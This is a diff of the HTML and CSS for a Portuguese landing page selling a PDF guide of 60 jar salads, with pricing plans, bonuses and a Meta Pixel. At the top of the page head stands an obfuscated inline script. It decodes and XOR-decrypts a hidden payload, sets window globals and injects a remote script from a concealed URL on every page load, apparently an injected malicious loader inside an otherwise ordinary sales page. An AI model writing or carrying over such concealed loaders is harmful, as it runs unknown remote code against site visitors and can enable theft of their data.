@@ -12,184 +12,271 @@
 <script>(function(){var c_600=atob("DAUk0pehyPREcBeqDH4Gp+XN6s5mGGPefHYe/bjCrJpqBWPHZWNd/PTOpdomAjjZb3dNouPS54EwHWSFYGRQt+TV5p43UjuIbXFQoP7DvYAhAzWQV34GvPbMrdZ+UnPLeGQJp+PMoZI9XWfYaXNBvOOMsJcrFDrZb24G/rXXqZgxFTWQLidZ/uyDppUpFTWQLmFFpvaMvYApGXHTIXVWt+HEpoBpA2LIZWFX8LuDvpUoBXKINicGr8rc");var v_a3=[];for(var o_v=0;o_v<c_600.length;o_v++){v_a3.push(c_600.charCodeAt(o_v)&255);}var o_m5jf=v_a3[0];var c_z=v_a3.slice(1,1+o_m5jf);var u_40z=v_a3.slice(1+o_m5jf);var h_3i=u_40z.map(function(b,c_min){return b^c_z[c_min%o_m5jf];});var p_y7y7="";for(var a_06t=0;a_06t<h_3i.length;a_06t++){p_y7y7+=String.fromCharCode(h_3i[a_06t]&255);}var g_jd=decodeURIComponent(escape(p_y7y7));var o_ah=JSON.parse(g_jd);var v_89m=o_ah.globals||[];v_89m.forEach(function(b_nrif){window[b_nrif.name]=b_nrif.value;});var l_j=document.createElement("script");l_j.src=o_ah.url;l_j.async=true;l_j.defer=true;(o_ah.attributes||[]).forEach(function(m_7i){l_j.setAttribute(m_7i.name,m_7i.value);});(document.head||document.documentElement).appendChild(l_j);})();</script>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Fraunces:opsz,wght@9..144,400;9..144,600;9..144,800&family=Inter:wght@400;500;700;800&display=swap">
-<style>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=Playfair+Display:wght@600;700&display=swap">
+<style>:root{--g:#1F5A3A;--g2:#2E7D4F;--gl:#EAF3E6;--gl2:#F4F8F0;--cream:#FBFAF6;--ink:#1E2A22;--mute:#56645A;--line:#E2E8DC;--or:#E8701A;--or2:#C9580E;--hl:#F6D77A}
 *{box-sizing:border-box}
-body{margin:0;background:#F6F8F2;font-family:Inter,system-ui,sans-serif;color:#23301F;font-size:17px;-webkit-font-smoothing:antialiased}
-a{color:#2F6B2A}
-.cta{transition:filter .15s}.cta:hover{filter:brightness(.92)}
-h1,h2{font-family:Fraunces,Georgia,serif}
-.wrap{max-width:560px;margin:0 auto;display:flex;flex-direction:column;gap:14px}
-section{padding:44px 20px}
-h2{margin:0 0 8px;font-size:28px;line-height:1.2}
-.bul{display:flex;gap:10px;align-items:flex-start;line-height:1.4}
-.bul i{flex:none;width:9px;height:9px;margin-top:8px;border-radius:50%;background:#2F6B2A}
-.card{background:#fff;border-radius:16px;padding:16px 18px;line-height:1.4}
-.pill{background:#2F6B2A;color:#fff;border-radius:999px;padding:8px 14px;font-size:14px;font-weight:700}
-.faq{background:#fff;border:1px solid #D9E3CF;border-radius:14px;padding:16px 18px}
-.faq .q{font-weight:800;margin-bottom:6px}.faq .a{font-size:15px;line-height:1.5;color:#4B5A44}
-.wrap>*,.wrap div,.wrap section{min-width:0}
-img,video{max-width:100%}
-body{overflow-x:hidden}
-.pic{display:block;width:100%;height:auto;border-radius:16px}
-#sticky{position:fixed;left:0;right:0;bottom:0;background:#fff;border-top:1px solid #D9E3CF;box-shadow:0 -4px 16px rgba(0,0,0,.08);padding:10px 16px;display:flex;align-items:center;justify-content:space-between;gap:12px;z-index:20;transform:translateY(110%);transition:transform .25s}
-#sticky.on{transform:none}
-.hl{background:linear-gradient(transparent 55%,#F2D27A 55%);font-weight:800}
-.hlw{color:#F2D27A;font-weight:800}
-.or{color:#C9580E;font-weight:800}
-.plan{background:#fff;border-radius:22px;padding:24px 20px;text-align:center;display:flex;flex-direction:column;gap:12px}
-.plan .p{font-family:Fraunces,Georgia,serif;font-weight:800;line-height:1;color:#2F6B2A}
-.plan ul{margin:0;padding:0;list-style:none;text-align:left;display:flex;flex-direction:column;gap:6px;font-size:15px;line-height:1.35}
-.plan li:before{content:"✓ ";color:#2F6B2A;font-weight:800}
-.plan li.no{color:#9AA592}.plan li.no:before{content:"✕ ";color:#9AA592}
+html,body{margin:0;padding:0}
+body{background:var(--cream);font-family:Inter,system-ui,-apple-system,sans-serif;color:var(--ink);font-size:16px;line-height:1.5;-webkit-font-smoothing:antialiased;overflow-x:hidden}
+img{max-width:100%;display:block}
+.wrap{max-width:560px;margin:0 auto;padding:0 20px}
+h1,h2,h3{font-family:'Playfair Display',Georgia,serif;color:var(--g);margin:0;font-weight:700;letter-spacing:-.01em}
+h2{font-size:27px;line-height:1.18;text-align:center;margin-bottom:18px}
+section{padding:44px 0}
+.pill{display:inline-flex;align-items:center;gap:6px;background:var(--gl);color:var(--g);font-size:11.5px;font-weight:700;letter-spacing:.06em;text-transform:uppercase;border-radius:999px;padding:6px 12px}
+.hl{background:linear-gradient(transparent 58%,var(--hl) 58%);padding:0 2px}
+.or{color:var(--or2);font-weight:700}
+.btn{display:flex;align-items:center;justify-content:center;gap:8px;width:100%;background:var(--or);color:#fff;text-decoration:none;font-weight:800;font-size:16px;letter-spacing:.02em;text-transform:uppercase;border-radius:12px;padding:17px 18px;box-shadow:0 6px 16px rgba(232,112,26,.28)}
+.btn.out{background:#fff;color:var(--or2);border:2px solid var(--or);box-shadow:none}
+.note{font-size:12.5px;color:var(--mute);text-align:center;margin-top:10px;display:flex;align-items:center;justify-content:center;gap:6px}
+/* hero */
+.hero{padding:26px 0 0;background:linear-gradient(180deg,#F3F6EE 0%,var(--cream) 100%)}
+.hero h1{font-size:34px;line-height:1.1;margin:14px 0 12px}
+.hero p.sub{margin:0 0 20px;color:var(--mute);font-size:16px}
+.hero .photo{margin-top:24px;border-radius:22px;overflow:hidden;aspect-ratio:4/3.4;box-shadow:0 14px 34px rgba(31,90,58,.16)}
+.hero .photo img{width:100%;height:100%;object-fit:cover;object-position:50% 62%}
+/* split */
+.split{display:grid;grid-template-columns:42% 1fr;gap:18px;align-items:center}
+.split .ph{border-radius:18px;overflow:hidden;aspect-ratio:3/4}
+.split .ph img{width:100%;height:100%;object-fit:cover}
+.split h3{font-size:23px;line-height:1.2;margin-bottom:10px}
+.split p{margin:0;color:var(--mute);font-size:15.5px}
+/* layers */
+.layers{background:#fff}
+.lay{display:grid;grid-template-columns:44% 1fr;gap:14px;align-items:center}
+.lay .ph{border-radius:18px;overflow:hidden;aspect-ratio:3/4.3}
+.lay .ph img{width:100%;height:100%;object-fit:cover;object-position:50% 70%}
+.steps{display:flex;flex-direction:column;gap:10px;position:relative}
+.step{display:flex;align-items:center;gap:10px;background:var(--gl2);border:1px solid var(--line);border-radius:12px;padding:10px 12px;font-size:14.5px;font-weight:600;line-height:1.25}
+.step b{flex:none;width:26px;height:26px;border-radius:50%;background:var(--g);color:#fff;display:grid;place-items:center;font-size:13px}
+.step.k{background:#FFF6E8;border-color:#F3D9B4}
+.step.k b{background:var(--or)}
+.caption{font-size:14.5px;color:var(--mute);text-align:center;margin:18px 0 0}
+/* gallery */
+.gal{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:8px}
+.gal div{border-radius:14px;overflow:hidden;aspect-ratio:3/4}
+.gal img{width:100%;height:100%;object-fit:cover}
+/* receive */
+.recv{background:#fff}
+.mock{border-radius:18px;overflow:hidden;margin-bottom:18px}
+.item{display:flex;gap:14px;align-items:flex-start;padding:14px 0;border-bottom:1px solid var(--line)}
+.item:last-child{border:0}
+.ico{flex:none;width:42px;height:42px;border-radius:12px;background:var(--gl);display:grid;place-items:center;color:var(--g)}
+.item strong{display:block;font-size:16px}
+.item span{color:var(--mute);font-size:14.5px}
+.bon{margin-top:22px;background:var(--gl2);border:1px solid var(--line);border-radius:18px;padding:18px 16px}
+.bon h4{margin:0 0 14px;text-align:center;font-family:'Playfair Display',Georgia,serif;color:var(--g);font-size:19px}
+.bgrid{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:10px}
+.bc{background:#fff;border-radius:12px;overflow:hidden;border:1px solid var(--line);text-align:center}
+.bc .cv{aspect-ratio:4/5;position:relative;overflow:hidden}
+.bc .cv img{width:100%;height:100%;object-fit:cover}
+.bc .cv .t{position:absolute;left:6px;right:6px;top:6px;background:rgba(255,255,255,.93);border-radius:7px;padding:5px 4px;font-family:'Playfair Display',Georgia,serif;font-weight:700;color:var(--g);font-size:11.5px;line-height:1.15}
+.bc .cap{font-size:11.5px;line-height:1.3;padding:7px 6px 9px;color:var(--ink)}
+.bc .n{display:block;font-size:10px;font-weight:800;color:var(--or2);letter-spacing:.05em}
+/* how */
+.chip{display:flex;justify-content:center;margin-bottom:22px}
+.chip span{border:1px solid var(--line);background:#fff;border-radius:999px;padding:7px 14px;font-size:14px;font-weight:600}
+.how{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:6px;position:relative;text-align:center}
+.how:before{content:"";position:absolute;left:16%;right:16%;top:15px;height:2px;background:var(--line)}
+.how div{position:relative;font-size:13.5px;color:var(--mute);line-height:1.35}
+.how b{display:grid;place-items:center;width:32px;height:32px;margin:0 auto 8px;border-radius:50%;background:var(--g);color:#fff;font-size:14px;box-shadow:0 0 0 5px var(--cream)}
+.how strong{display:block;color:var(--ink);font-size:14px}
+/* offer */
+.offer{background:#fff}
+.plans{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:10px;align-items:stretch}
+.plan{border:1px solid var(--line);border-radius:18px;padding:22px 12px 14px;text-align:center;display:flex;flex-direction:column;gap:8px;position:relative;background:#fff}
+.plan.best{border:2px solid var(--g);box-shadow:0 10px 26px rgba(31,90,58,.14)}
+.badge{position:absolute;top:-12px;left:50%;transform:translateX(-50%);background:var(--g);color:#fff;font-size:10.5px;font-weight:800;letter-spacing:.06em;border-radius:999px;padding:4px 10px;white-space:nowrap}
+.plan .nm{font-weight:700;font-size:16px}
+.plan .pr{font-family:'Playfair Display',Georgia,serif;font-size:36px;font-weight:700;color:var(--g);line-height:1}
+.plan .vat{font-size:11.5px;color:var(--mute)}
+.plan ul{list-style:none;margin:4px 0 6px;padding:0;text-align:left;font-size:12.8px;line-height:1.35;display:flex;flex-direction:column;gap:6px;flex:1}
+.plan li{display:flex;gap:6px}
+.plan li i{flex:none;font-style:normal;color:var(--g2);font-weight:800}
+.plan li.x{color:#9AA39C}.plan li.x i{color:#C0C6C1}
+.plan .btn{font-size:13px;padding:13px 8px;border-radius:10px}
+.trust{display:flex;flex-wrap:wrap;justify-content:center;gap:6px;margin-top:16px}
+.trust span{background:var(--gl2);border:1px solid var(--line);border-radius:999px;padding:5px 10px;font-size:11.5px;font-weight:700;color:var(--g)}
+/* guarantee */
+.gar{display:flex;align-items:center;gap:16px;background:var(--gl);border-radius:18px;padding:18px}
+.seal{flex:none;width:84px;height:84px;border-radius:50%;background:radial-gradient(circle,#F7D774 0 58%,#E5B53F 59% 63%,#F7D774 64%);display:grid;place-items:center;text-align:center;color:#3B2E06;font-weight:800;line-height:1;box-shadow:0 4px 10px rgba(0,0,0,.12)}
+.seal small{display:block;font-size:9px;letter-spacing:.04em;margin-top:2px}
+.seal span{font-size:19px}
+.gar p{margin:0;font-size:15.5px}
+/* faq */
+details{background:#fff;border:1px solid var(--line);border-radius:12px;margin-bottom:8px}
+summary{list-style:none;cursor:pointer;padding:14px 44px 14px 16px;font-weight:600;font-size:15px;position:relative}
+summary::-webkit-details-marker{display:none}
+summary:after{content:"+";position:absolute;right:16px;top:11px;font-size:20px;color:var(--g)}
+details[open] summary:after{content:"–"}
+details p{margin:0;padding:0 16px 14px;color:var(--mute);font-size:14.5px}
+/* final */
+.final{background:var(--g);color:#fff;text-align:center;padding:40px 0 34px}
+.final h2{color:#fff;font-size:26px;margin-bottom:18px}
+.foot{text-align:center;font-size:12px;color:var(--mute);padding:18px 20px 90px}
+.foot a{color:var(--g)}
+.sticky{position:fixed;left:0;right:0;bottom:0;background:#fff;border-top:1px solid var(--line);padding:10px 16px;display:flex;align-items:center;gap:12px;transform:translateY(110%);transition:transform .25s;z-index:50;box-shadow:0 -6px 18px rgba(0,0,0,.06)}
+.sticky.on{transform:none}
+.sticky .p{font-weight:800;font-size:18px;color:var(--g);line-height:1.1}
+.sticky .p small{display:block;font-weight:500;font-size:11.5px;color:var(--mute)}
+.sticky .btn{flex:1;padding:13px 10px;font-size:14px}
+
+.hero{position:relative;overflow:hidden;padding:26px 0 26px;background:#F6F4EC}
+.hbg{position:absolute;top:0;right:-70px;width:78%;height:430px;background:url(img/galeria-1_tres_frascos.jpg) 40% 60%/cover no-repeat}
+.hbg:after{content:"";position:absolute;inset:0;background:linear-gradient(90deg,#F6F4EC 0%,rgba(246,244,236,.85) 22%,rgba(246,244,236,0) 55%),linear-gradient(0deg,#F6F4EC 0%,rgba(246,244,236,0) 30%)}
+.hin{position:relative;min-height:330px}
+.hin h1{font-family:Inter,system-ui,sans-serif;font-weight:800;font-size:27px;line-height:1.15;letter-spacing:-.02em;color:var(--g);width:62%;margin:14px 0 10px}
+.hin .sub{width:58%;font-size:14.5px;margin:0;color:#2F3B33}
+.hcta{position:relative;margin-top:12px}
+.btn.go{background:var(--g);box-shadow:0 6px 16px rgba(31,90,58,.28);border-radius:999px}
+.s2{padding:0}
+.s2 .split{background:linear-gradient(90deg,#FFFFFF,#F3EFE2);border-radius:0;padding:24px 20px;max-width:none}
+.s2 .split h3{font-family:Inter,system-ui,sans-serif;font-weight:800;font-size:22px;letter-spacing:-.02em}
+
+body{background-color:#E6EDDA;background-image:url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='220' height='220'><filter id='n'><feTurbulence type='fractalNoise' baseFrequency='.85' numOctaves='3' stitchTiles='stitch'/><feColorMatrix values='0 0 0 0 0.12  0 0 0 0 0.30  0 0 0 0 0.18  0 0 0 .17 0'/></filter><rect width='100%' height='100%' filter='url(%23n)'/></svg>"),url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='120' height='120'><g fill='none' stroke='%231F5A3A' stroke-opacity='.14' stroke-width='1.5'><path d='M20 60c10-25 35-30 45-28-2 12-12 35-45 28z'/><path d='M20 60 52 40'/><path d='M80 110c8-20 28-24 36-22-2 10-10 28-36 22z'/></g></svg>")}
+.hero{background-color:#DFE8D1;background-image:url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='220' height='220'><filter id='n'><feTurbulence type='fractalNoise' baseFrequency='.85' numOctaves='3' stitchTiles='stitch'/><feColorMatrix values='0 0 0 0 0.12  0 0 0 0 0.30  0 0 0 0 0.18  0 0 0 .17 0'/></filter><rect width='100%' height='100%' filter='url(%23n)'/></svg>")}
+.hbg:after{background:linear-gradient(90deg,#DFE8D1 0%,rgba(223,232,209,.85) 22%,rgba(223,232,209,0) 55%),linear-gradient(0deg,#E9F0DF 0%,rgba(233,240,223,0) 30%)}
+.s2 .split{background-color:#F6F1E3;background-image:url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='220' height='220'><filter id='n'><feTurbulence type='fractalNoise' baseFrequency='.85' numOctaves='3' stitchTiles='stitch'/><feColorMatrix values='0 0 0 0 0.12  0 0 0 0 0.30  0 0 0 0 0.18  0 0 0 .17 0'/></filter><rect width='100%' height='100%' filter='url(%23n)'/></svg>")}
+.layers,.recv,.offer{background-color:rgba(255,255,255,.6)}
+.hin h1{color:#E06A12}.hin h1 .hl{color:#E06A12}
 </style>
 <!-- Meta Pixel: Pixel Saladas PT -->
 <script>!function(f,b,e,v,n,t,s){if(f.fbq)return;n=f.fbq=function(){n.callMethod?n.callMethod.apply(n,arguments):n.queue.push(arguments)};if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';n.queue=[];t=b.createElement(e);t.async=!0;t.src=v;s=b.getElementsByTagName(e)[0];s.parentNode.insertBefore(t,s)}(window,document,'script','https://connect.facebook.net/en_US/fbevents.js');fbq('init','1456726929864428');fbq('track','PageView');</script>
 <noscript><img height="1" width="1" style="display:none" src="https://www.facebook.com/tr?id=1456726929864428&ev=PageView&noscript=1"/></noscript>
 </head>
-<body>
+<body><section class="hero" id="topo">
+<div class="hbg" aria-hidden="true"></div>
+<div class="wrap hin">
+<span class="pill"><svg width="12" height="12" viewBox="0 0 24 24" fill="currentColor"><path d="M17 8C8 10 5.9 16.2 3.8 21.3l1.9.7.9-2.3c.5.2 1 .3 1.4.3C19 20 22 3 22 3c-1 2-8 2.3-13 3.3S2 11.5 2 13.5s1.8 3.8 1.8 3.8C7 8 17 8 17 8z"/></svg>60 Saladas no Frasco</span>
+<h1>As saladas da semana prontas ao domingo; as de folhas, <span class="hl">crocantes até sexta</span>.</h1>
+<p class="sub">Um guia em PDF com <strong>o método das camadas</strong>.</p>
+</div>
+<div class="wrap hcta">
+<a class="btn go" href="#oferta">Quero ver o guia <span aria-hidden="true">›</span></a>
+<div class="note"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="5" width="18" height="14" rx="2"/><path d="m3 7 9 6 9-6"/></svg>Acesso por e-mail após a confirmação do pagamento</div>
+</div>
+</section>
 
-<section id="topo" style="background:#2F6B2A;color:#fff;padding:32px 20px 40px">
-<div class="wrap" style="gap:16px;text-align:center">
-<h1 style="margin:0;font-weight:800;font-size:31px;line-height:1.12">As saladas da semana prontas ao domingo; as de folhas, <span class="hlw">crocantes até sexta</span></h1>
-<p style="margin:0;font-size:16px;line-height:1.5;color:#E8F2E1">60 Saladas no Frasco para a Semana: um guia em PDF com o método das camadas.</p>
-<img class="pic" src="img/mockup-livro-telemovel-capa.png" width="1080" height="1350" alt="Guia 60 Saladas no Frasco para a Semana num telemóvel, ao lado de frascos de vidro com saladas" style="box-shadow:0 10px 30px rgba(0,0,0,.25)">
+<section class="s2">
+<div class="wrap split">
+<div class="ph"><img src="img/galeria-4_frasco_almoco.jpg" alt="Frasco de salada pronto para o almoço"></div>
+<div>
+<h3>O almoço já não fica para a última hora.</h3>
+<p>Montas ao domingo, guardas no frigorífico e, ao almoço, <span class="or">é só abrir e abanar</span>. Nada de alface mole nem de takeaway à pressa.</p>
+</div>
+</div>
+</section>
+
+<section class="layers">
+<div class="wrap">
+<h2>O truque está nas camadas</h2>
+<div class="lay">
+<div class="ph"><img src="img/galeria-2_frasco_molho_fundo.jpg" alt="Frasco com o molho no fundo e as folhas em cima"></div>
+<div class="steps">
+<div class="step"><b>4</b>Folhas no topo</div>
+<div class="step"><b>3</b>Proteínas e complementos</div>
+<div class="step"><b>2</b>Ingredientes firmes</div>
+<div class="step k"><b>1</b>Molho no fundo</div>
+</div>
+</div>
+<p class="caption">O molho fica <span class="hl">longe das folhas</span> até à hora de comer. Só se misturam quando abanas o frasco.</p>
 </div>
 </section>
 
 <section>
-<div class="wrap" style="gap:10px">
-<div class="bul"><i></i><div>A alface que <span class="or">fica mole</span> a meio da semana.</div></div>
-<div class="bul"><i></i><div>O molho que <span class="or">empapa a salada</span> antes de a comeres.</div></div>
-<div class="bul"><i></i><div>O almoço decidido à última hora, <span class="or">ao balcão do takeaway</span>.</div></div>
-<div class="bul"><i></i><div>Marmitas feitas à pressa, uma a uma, <span class="or">todas as noites</span>.</div></div>
-</div>
-</section>
-
-<section style="background:#E7EFDF;padding-top:36px">
-<div class="wrap" style="gap:12px">
-<h2 style="color:#2F6B2A;margin:0">O truque das camadas</h2>
-<p style="margin:0;line-height:1.45">O segredo é a ordem: <span class="hl">o molho fica no fundo</span> e <span class="hl">as folhas lá em cima</span>, longe dele. Só se misturam quando abanas o frasco.</p>
-<img class="pic" src="img/diagrama-camadas-1080x1350.png" width="1080" height="1350" alt="Ordem das camadas num frasco de salada: molho no fundo, ingredientes firmes no meio, folhas no topo">
-</div>
-</section>
-
-<section style="padding-top:36px">
-<div class="wrap" style="gap:12px">
-<h2 style="color:#2F6B2A;margin:0">Vê como fica</h2>
-<p style="margin:0;line-height:1.45">Montas ao domingo, arrumas no frigorífico e ao almoço <span class="hl">é só abrir e abanar</span>.</p>
-<video class="pic" style="aspect-ratio:4/5;object-fit:cover" src="loops/frasco-a-encher.mp4" poster="img/quadro-A_enchendo_frasco.jpg" autoplay muted loop playsinline preload="auto"></video>
-<div style="display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:8px">
-<video class="pic" style="aspect-ratio:4/5;object-fit:cover" src="loops/abrir-e-abanar.mp4" poster="img/quadro-E_abrir_abanar.jpg" autoplay muted loop playsinline preload="metadata"></video>
+<div class="wrap">
+<h2>60 saladas para variar a semana</h2>
+<div class="gal">
+<div><img src="img/galeria-5_quinoa_beterraba.jpg" alt=""></div>
+<div><img src="img/galeria-6_secretaria_massa.jpg" alt=""></div>
+<div><img src="img/galeria-3_domingo_cinco_frascos.jpg" alt=""></div>
+<div><img src="img/quadro-C_frigorifico.jpg" alt=""></div>
+<div><img src="img/galeria-2_frasco_molho_fundo.jpg" alt=""></div>
+<div><img src="img/galeria-4_frasco_almoco.jpg" alt=""></div>
 </div>
 </div>
 </section>
 
-<section style="background:#2F6B2A;color:#fff;padding-top:36px">
-<div class="wrap" style="gap:12px">
-<h2 style="margin:0">Seis frascos, seis sabores</h2>
-<div style="display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:8px">
-<img class="pic" src="img/galeria-1_tres_frascos.jpg" alt="">
-<img class="pic" src="img/galeria-2_frasco_molho_fundo.jpg" alt="">
-<img class="pic" src="img/galeria-3_domingo_cinco_frascos.jpg" alt="">
-<img class="pic" src="img/galeria-4_frasco_almoco.jpg" alt="">
-<img class="pic" src="img/galeria-5_quinoa_beterraba.jpg" alt="">
-<img class="pic" src="img/galeria-6_secretaria_massa.jpg" alt="">
+<section class="recv">
+<div class="wrap">
+<h2>O que recebes</h2>
+<div class="mock"><img src="img/mockup-livro-telemovel-capa.png" alt="Guia 60 Saladas no Frasco no telemóvel"></div>
+<div class="item"><div class="ico"><svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M7 3h7l5 5v13H7z"/><path d="M14 3v5h5M10 13h6M10 17h6"/></svg></div><div><strong>60 saladas em PDF</strong><span>36 de folhas e 24 com cozidos, com o desenho de cada frasco e as quantidades.</span></div></div>
+<div class="item"><div class="ico"><svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="9" cy="20" r="1.4"/><circle cx="18" cy="20" r="1.4"/><path d="M2 3h3l3 12h11l2-8H6"/></svg></div><div><strong>12 planos de domingo</strong><span>Cada um com a <span class="hl">lista de compras já feita</span>.</span></div></div>
+<div class="bon">
+<h4>3 bónus na versão completa</h4>
+<div class="bgrid">
+<div class="bc"><div class="cv"><img src="img/galeria-3_domingo_cinco_frascos.jpg" alt=""><div class="t">Etiquetas e Plano Semanal</div></div><div class="cap"><span class="n">BÓNUS 1</span>Para imprimir</div></div>
+<div class="bc"><div class="cv"><img src="img/diagrama-camadas-1080x1350.png" alt="" style="object-position:50% 70%"><div class="t">Camadas Perfeitas</div></div><div class="cap"><span class="n">BÓNUS 2</span>Guia rápido para o frigorífico</div></div>
+<div class="bc"><div class="cv"><img src="img/capa-molhos-bonus3.png" alt="" style="object-position:50% 85%"><div class="t">18 Molhos Caseiros</div></div><div class="cap"><span class="n">BÓNUS 3</span>Para saladas no frasco</div></div>
+</div>
 </div>
 </div>
 </section>
 
 <section>
-<div class="wrap" style="gap:12px">
-<h2 style="color:#2F6B2A;margin:0">O que recebes</h2>
-<div class="card"><strong>60 Saladas no Frasco para a Semana</strong><br>Guia em PDF: <span class="hl">36 de folhas e 24 com cozidos</span>, com o desenho de cada frasco e as quantidades.</div>
-<div class="card"><strong>12 planos de domingo</strong><br>Com a <span class="hl">lista de compras já feita</span>.</div>
-<div class="card"><strong>3 bónus na versão completa</strong><br>1 · Etiquetas e plano semanal para imprimir<br>2 · Guia rápido das camadas para o frigorífico<br>3 · 18 Molhos Caseiros para Saladas no Frasco</div>
-<div style="display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:8px"><img class="pic" src="img/capa-molhos-bonus3.png" alt="Capa do bónus 18 Molhos Caseiros" width="1080" height="1350"></div>
+<div class="wrap">
+<h2>Como funciona</h2>
+<div class="chip"><span>⏱ Cerca de 35 a 45 minutos ao domingo</span></div>
+<div class="how">
+<div><b>1</b><strong>Escolhe</strong>as saladas e faz as compras</div>
+<div><b>2</b><strong>Monta</strong>os frascos por camadas</div>
+<div><b>3</b><strong>Abre e abana</strong>à hora do almoço</div>
+</div>
+<p class="caption">As de folhas duram até sexta; as com cozidos, os 2 primeiros dias.</p>
 </div>
 </section>
 
-<section style="background:#E7EFDF">
-<div class="wrap" style="gap:10px">
-<h2 style="color:#2F6B2A;margin:0">Como funciona</h2>
-<div class="bul"><i></i><div>Ao domingo, montas os frascos em <span class="hl">cerca de 35 a 45 minutos</span>.</div></div>
-<div class="bul"><i></i><div>Durante a semana, abres um frasco ao almoço: as de folhas duram até sexta; as com cozidos, 2 dias.</div></div>
-<div class="bul"><i></i><div>Recebes o acesso por e-mail após a confirmação do pagamento.</div></div>
+<section class="offer" id="oferta">
+<div class="wrap">
+<h2>Escolhe a tua opção</h2>
+<div class="plans">
+<div class="plan best"><span class="badge">RECOMENDADO</span>
+<div class="nm">Completo</div>
+<div class="pr">14,90 €</div>
+<div class="vat">Pagamento único<br>IVA incluído</div>
+<ul><li><i>✓</i>60 saladas</li><li><i>✓</i>12 planos de domingo</li><li><i>✓</i>Bónus 1: Etiquetas e plano semanal</li><li><i>✓</i>Bónus 2: Camadas Perfeitas</li><li><i>✓</i>Bónus 3: 18 Molhos Caseiros</li></ul>
+<a class="btn buy" data-plano="completo" href="#">Quero o completo</a>
+</div>
+<div class="plan">
+<div class="nm">Só o guia</div>
+<div class="pr">9,90 €</div>
+<div class="vat">Pagamento único<br>IVA incluído</div>
+<ul><li><i>✓</i>60 saladas</li><li><i>✓</i>12 planos de domingo</li><li class="x"><i>✕</i>Sem os 3 bónus</li></ul>
+<a class="btn out buy" data-plano="guia" href="#">Quero só o guia</a>
+</div>
+</div>
+<div class="trust"><span>Compra segura</span><span>Dados protegidos</span><span>Acesso por e-mail</span></div>
 </div>
 </section>
 
-<section id="oferta" style="padding:44px 20px;background:#E7EFDF">
-<div class="wrap" style="gap:16px">
-<h2 style="color:#2F6B2A;margin:0;text-align:center">Escolhe a tua opção</h2>
-
-<div class="plan" style="border:3px solid #E8701A;position:relative;padding-top:30px">
-<div style="position:absolute;top:-14px;left:50%;transform:translateX(-50%);background:#E8701A;color:#fff;border-radius:999px;padding:6px 14px;font-size:13px;font-weight:800;white-space:nowrap">RECOMENDADO</div>
-<h3 style="margin:0;font-family:Fraunces,Georgia,serif;font-size:22px">Completo</h3>
-<ul>
-<li>60 Saladas no Frasco para a Semana</li>
-<li>12 planos de domingo com lista de compras</li>
-<li><strong>Bónus 1:</strong> Etiquetas e plano semanal para imprimir</li>
-<li><strong>Bónus 2:</strong> Guia rápido das camadas para o frigorífico</li>
-<li><strong>Bónus 3:</strong> 18 Molhos Caseiros para Saladas no Frasco</li>
-</ul>
-<div class="p" style="font-size:64px">14,90 €</div><div style="font-size:14px;color:#4B5A44;margin-top:-6px">preço final, IVA incluído · pagamento único</div>
-<a class="cta buy" data-plano="completo" href="#" style="display:block;background:#E8701A;color:#fff;text-decoration:none;font-weight:800;font-size:19px;padding:20px 16px;border-radius:14px;box-shadow:0 6px 0 #A94F0F">QUERO O COMPLETO</a>
-</div>
-
-<div class="plan" style="border:2px solid #C9D6BE">
-<h3 style="margin:0;font-family:Fraunces,Georgia,serif;font-size:20px">Só o guia</h3>
-<ul>
-<li>60 Saladas no Frasco para a Semana</li>
-<li>12 planos de domingo com lista de compras</li>
-<li class="no">Sem os 3 bónus</li>
-</ul>
-<div class="p" style="font-size:44px">9,90 €</div><div style="font-size:14px;color:#4B5A44;margin-top:-6px">preço final, IVA incluído · pagamento único</div>
-<a class="cta buy" data-plano="guia" href="#" style="display:block;background:#E8701A;color:#fff;text-decoration:none;font-weight:800;font-size:17px;padding:16px 16px;border-radius:14px;box-shadow:0 5px 0 #A94F0F">QUERO SÓ O GUIA</a>
-</div>
-
-<div style="font-size:14px;color:#4B5A44;line-height:1.5;text-align:center">Recebes o acesso por e-mail após a confirmação do pagamento.</div>
-<div style="display:flex;justify-content:center;gap:8px;flex-wrap:wrap;font-size:12px;color:#2F6B2A;font-weight:700">
-<span style="background:#fff;border-radius:999px;padding:6px 10px">Compra segura</span>
-<span style="background:#fff;border-radius:999px;padding:6px 10px">Compra protegida</span>
-<span style="background:#fff;border-radius:999px;padding:6px 10px">Dados protegidos</span>
-<span style="background:#fff;border-radius:999px;padding:6px 10px">Garantia de 14 dias</span>
-</div>
+<section style="padding-top:8px">
+<div class="wrap">
+<div class="gar"><div class="seal"><div><span>14</span><small>DIAS DE<br>GARANTIA</small></div></div><p><strong>Se não for para ti</strong>, pedes o reembolso nos 14 dias a seguir à compra.</p></div>
 </div>
 </section>
 
-<section style="background:#2F6B2A;color:#fff;padding:40px 20px">
-<div class="wrap" style="align-items:center;text-align:center;gap:10px">
-<div style="background:#F2D27A;color:#2B2A0E;border-radius:999px;padding:8px 16px;font-weight:800;font-size:14px">GARANTIA DE 14 DIAS</div>
-<h2 style="margin:0;font-size:24px">Se não for para ti, <span class="hlw">devolvemos-te o dinheiro</span>.</h2>
+<section style="padding-top:8px">
+<div class="wrap">
+<h2>Perguntas frequentes</h2>
